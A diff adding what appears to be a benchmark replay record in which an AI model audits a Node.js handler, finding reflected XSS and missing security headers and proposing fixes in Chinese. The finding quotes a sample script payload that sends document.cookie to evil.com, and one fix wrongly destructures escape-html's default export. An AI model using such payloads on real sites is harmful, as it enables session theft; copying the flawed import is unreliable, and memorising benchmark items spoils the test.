@@ -1,0 +1,20 @@
+{
+  "messageCount" : 1,
+  "modelId" : "glm-4.5",
+  "protocol" : "OPENAI_COMPATIBLE",
+  "requestHash" : "14ab89201c7446726774dc9770c8fb9cd7919de4185f5b1c72abf569ddbb2772",
+  "result" : {
+    "fullAnswer" : "{\"is_vulnerable\": true, \"findings\": [{\"type\": \"反射型 XSS（Cross-Site Scripting）\", \"location\": \"greet 函数：res.send(`<h1>Hello, ${user}!</h1>`)，第 4 行\", \"reason\": \"req.query.user 是用户可控的污点源，未经任何 HTML 实体编码或净化处理，直接通过模板字符串拼接到响应体中；同时响应头被显式设置为 Content-Type: text/html，浏览器会解析其中的 HTML/JavaScript。攻击者可构造如 ?user=<script>document.location='https://evil.com/?c='+document.cookie</script> 或 <img src=x onerror=alert(1)> 的 URL，窃取 Cookie/Session、伪造页面内容或执行任意前端操作，属于典型的源到汇（source-to-sink）污点传播漏洞。\"}, {\"type\": \"配置缺陷（缺失安全响应头）\", \"location\": \"greet 函数：res.set('Content-Type', 'text/html')\", \"reason\": \"响应未设置 Content-Security-Policy（CSP）、X-Content-Type-Options 等防护性响应头，缺少纵深防御层，使得 XSS 一旦出现即可直接被利用，无法通过浏览器策略缓解危害。\"}], \"fix_suggestions\": [\"对输出到 HTML 的用户输入进行上下文相关的实体编码，例如使用 escape-html 库：const {escapeHtml} = require('escape-html'); res.send(`<h1>Hello, ${escapeHtml(user)}!</h1>`);\", \"优先使用默认开启自动转义的模板引擎（如 EJS 的 <%= %>、Handlebars）渲染 HTML，避免手写字符串拼接。\", \"为该接口设置 Content-Type: text/plain（若无需渲染 HTML），或添加全局中间件设置 Content-Security-Policy: default-src 'self' 等安全响应头作为纵深防御。\", \"引入自动化安全测试（如 eslint-plugin-security、SAST 污点分析规则）持续拦截 HTML 拼接用户输入的代码模式。\"]}",
+    "fullThinking" : "The user wants me to audit the Node.js code for security vulnerabilities. The code shows a reflected XSS vulnerability where user input from `req.query.user` is directly interpolated into an HTML response without sanitization.\n\nLet me analyze:\n\n```javascript\nfunction greet(req, res) {\n  const user = req.query.user;\n  res.set('Content-Type', 'text/html');\n  res.send(`<h1>Hello, ${user}!</h1>`);\n}\n```\n\nVulnerability: Reflected XSS\n- `req.query.user` is user-controlled input (taint source)\n- It's directly interpolated into an HTML template\n- The response is sent with `Content-Type: text/html`\n- No encoding/sanitization is applied\n\nAttack example: `?user=<script>alert(1)</script>` or `?user=<img src=x onerror=alert(1)>`\n\nFix suggestions:\n1. HTML-encode the user input before output (e.g., using `escape-html` library)\n2. Use template engines with auto-escaping (e.g., EJS, Handlebars with proper escaping)\n3. Set Content-Security-Policy headers\n4. If possible, return JSON instead of HTML\n\nOutput must be pure JSON per the contract, no other content.",
+    "finishReason" : "stop",
+    "timedOut" : false,
+    "error" : null,
+    "errorCode" : null,
+    "model" : "glm-4.5",
+    "promptTokens" : 190,
+    "completionTokens" : 698,
+    "toolCalls" : [ ]
+  },
+  "schema" : "benchmark-replay/1",
+  "snapshotId" : "cc86c109e92ec8642ddd02738ff98022a2780efe09656e4bcf50d301f1c16760"
+}
